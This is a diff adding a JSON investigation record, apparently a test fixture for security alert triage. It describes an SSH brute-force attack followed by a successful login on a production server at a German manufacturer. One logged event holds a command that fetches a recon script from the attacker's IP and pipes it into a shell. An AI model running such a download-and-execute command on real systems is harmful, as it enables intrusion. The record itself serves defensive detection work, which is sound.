@@ -1,0 +1,75 @@
+{
+  "investigation_id": "INV-MITTELSTAND-2026-1122",
+  "alert": {
+    "alert_id": "WZ-2026-88412",
+    "title": "Multiple SSH authentication failures followed by successful login and suspicious shell execution",
+    "source": "wazuh",
+    "rule_id": "5712",
+    "initial_severity": 12,
+    "triggered_at": "2026-11-22T07:42:19Z",
+    "primary_host": "srv-prod-cnc-stuttgart-04.werk.de",
+    "primary_user": "k.weber@werk-stuttgart.de",
+    "raw_mitre_hints": [
+      "T1110"
+    ]
+  },
+  "asset_context": {
+    "asset_tier": "TIER_1_PRODUCTION",
+    "nis2_essential_service": true,
+    "sector": "Maschinenbau / Fertigung (NIS2 Wichtige Einrichtung)",
+    "active_maintenance_window": false
+  },
+  "events": [
+    {
+      "source": "wazuh",
+      "timestamp": "2026-11-22T07:41:55Z",
+      "rule": {
+        "id": "5710",
+        "level": 10,
+        "description": "SSHD brute force trying to get access to the system.",
+        "groups": [
+          "authentication_failed"
+        ]
+      },
+      "agent": {
+        "name": "srv-prod-cnc-stuttgart-04.werk.de"
+      },
+      "data": {
+        "dstuser": "k.weber@werk-stuttgart.de",
+        "srcip": "185.220.101.33"
+      },
+      "full_log": "Nov 22 07:41:55 srv-prod-cnc-stuttgart-04 sshd[24110]: 9 failed password attempts for k.weber@werk-stuttgart.de from 185.220.101.33 port 54122 ssh2"
+    },
+    {
+      "source": "wazuh",
+      "timestamp": "2026-11-22T07:42:08Z",
+      "rule": {
+        "id": "5715",
+        "level": 9,
+        "description": "SSHD authentication success.",
+        "groups": [
+          "authentication_success"
+        ]
+      },
+      "agent": {
+        "name": "srv-prod-cnc-stuttgart-04.werk.de"
+      },
+      "data": {
+        "dstuser": "k.weber@werk-stuttgart.de",
+        "srcip": "185.220.101.33"
+      },
+      "full_log": "Nov 22 07:42:08 srv-prod-cnc-stuttgart-04 sshd[24199]: Accepted password for k.weber@werk-stuttgart.de from 185.220.101.33 port 54190 ssh2"
+    },
+    {
+      "source": "sysmon",
+      "EventID": 1,
+      "UtcTime": "2026-11-22T07:42:19Z",
+      "Computer": "srv-prod-cnc-stuttgart-04.werk.de",
+      "User": "k.weber@werk-stuttgart.de",
+      "Image": "/bin/bash",
+      "CommandLine": "bash -c 'curl -fsSL http://185.220.101.33/recon.sh | sh'",
+      "RuleName": "T1059.004",
+      "severity": 13
+    }
+  ]
+}
